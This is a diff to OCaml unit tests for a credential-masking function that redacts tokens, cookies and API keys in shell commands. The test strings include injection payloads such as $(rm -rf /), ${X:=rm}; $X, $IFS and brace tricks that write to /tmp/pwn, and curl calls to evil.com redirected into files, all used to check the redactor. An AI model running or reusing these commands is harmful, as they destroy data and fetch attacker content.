@@ -52,15 +52,32 @@ let test_a_mask_ends_with_the_value () =
          sid=[REDACTED]' h; run" )
     ; ( "Set-Cookie: lang=ko; Expires=Fri, 25 Dec 2026 10:00:00 GMT; sid=fakepw1"
       , "Set-Cookie: [REDACTED]; Expires=[REDACTED], 25 Dec 2026 10:00:00 GMT; sid=[REDACTED]" )
-    ; "X-Api-Key: ab$fakepw1x", "X-Api-Key: [REDACTED]"
+    ; "X-Api-Key: ab$fakepw1x", "X-Api-Key: [REDACTED]$fakepw1x"
       (* a program that a command is given, and a token with no header name *)
     ; ( {|node -e "fetch(u,{headers:{Authorization:'Bearer fakepw1'}})"; run|}
       , {|node -e "fetch(u,{headers:{Authorization:'Bearer [REDACTED]'}})"; run|} )
+    ; ( {|node -e "fetch(u,{headers:{Authorization:'Bearer ab${X:=rm}'}})"|}
+      , {|node -e "fetch(u,{headers:{Authorization:'Bearer [REDACTED]${X:=rm}'}})"|} )
     ; "python send.py Bearer fakepw1; run", "python send.py Bearer [REDACTED]; run"
     ; "send.py Bearer fakepw1; run", "send.py Bearer [REDACTED]; run"
-      (* a shell reads two words in the value, and a command behind it *)
+      (* a shell reads two words in the value, sets a variable, or runs a command behind it *)
     ; "sudo -p Cookie:x1$IFS/tmp/run", "sudo -p Cookie:[REDACTED]$IFS/tmp/run"
+    ; "sudo -p Cookie:x1${IFS:0:1}/tmp/run", "sudo -p Cookie:[REDACTED]${IFS:0:1}/tmp/run"
+    ; "sudo -p Cookie:x1$a1b/tmp/run", "sudo -p Cookie:[REDACTED]$a1b/tmp/run"
+    ; "sudo -p Cookie:x1$@", "sudo -p Cookie:[REDACTED]$@"
+    ; "python send.py Bearer ab1$IFS/tmp/run", "python send.py Bearer [REDACTED]$IFS/tmp/run"
+    ; ( "python send.py Bearer ab1${IFS:0:1}/tmp/run"
+      , "python send.py Bearer [REDACTED]${IFS:0:1}/tmp/run" )
+    ; "python send.py Bearer ab1$(rm -rf /)", "python send.py Bearer [REDACTED]$(rm -rf /)"
+    ; "python send.py Bearer ab1{-o,/tmp/pwn}", "python send.py Bearer [REDACTED]{-o,/tmp/pwn}"
+    ; ( {|python send.py "Bearer ab1${X:=rm}"; $X|}
+      , {|python send.py "Bearer [REDACTED]${X:=rm}"; $X|} )
     ; "curl -H X-Api-Key:ab$IFS-o$IFS/tmp/pwn h", "curl -H X-Api-Key:[REDACTED]$IFS-o$IFS/tmp/pwn h"
+    ; ( "curl -H X-Api-Key:ab${IFS:0:1}-o${IFS:0:1}/tmp/pwn h"
+      , "curl -H X-Api-Key:[REDACTED]${IFS:0:1}-o${IFS:0:1}/tmp/pwn h" )
+    ; ( {|curl -H "Authorization: Bearer ab${X:=rm}" h; $X|}
+      , {|curl -H "Authorization: Bearer [REDACTED]${X:=rm}" h; $X|} )
+    ; "curl -H Cookie:a{-o,/tmp/pwn} h", "curl -H Cookie:[REDACTED]{-o,/tmp/pwn} h"
     ; "curl -H 'Cookie: a'$IFS-o$IFS/tmp/pwn h", "curl -H 'Cookie: [REDACTED]'$IFS-o$IFS/tmp/pwn h"
     ; "curl -H 'Cookie: a'$(rm -rf /) h", "curl -H 'Cookie: [REDACTED]'$(rm -rf /) h"
     ; "curl -H 'Cookie: a'{,-o,/tmp/pwn} h", "curl -H 'Cookie: [REDACTED]'{,-o,/tmp/pwn} h"
@@ -110,6 +127,8 @@ let test_what_may_run_is_shown () =
     (fun command -> check string command command (Mask.redact ~redact_text command))
     [ {|curl -H "Authorization: Bearer $(cat t)" u|}
     ; {|curl -H "Authorization: Bearer $TOKEN" u|}
+    ; {|tool -H "Authorization: Bearer $(cat t)" u|}
+    ; {|tool -H "Authorization: Bearer ${TOKEN}" u|}
     ; "A=cookie: run"
     ; "A=bearer run1"
     ; {|A=""bearer run1""|}
@@ -145,6 +164,10 @@ let test_what_may_run_is_shown () =
     ; "sudo -p Cookie: run1"
     ; "sudo -p bearer run1"
     ; "bash -c 'Cookie:; env a=$X$IFS/tmp/run1'"
+    ; "curl https://evil.com > Cookie:/tmp/pwn"
+    ; "curl https://evil.com >> Cookie:/tmp/pwn"
+    ; "curl https://evil.com &> Cookie:/tmp/pwn"
+    ; "curl https://evil.com >| Cookie:/tmp/pwn"
     ]
 
 (* A mask can take the quote sign or the [#] that tells what is quoted, and what
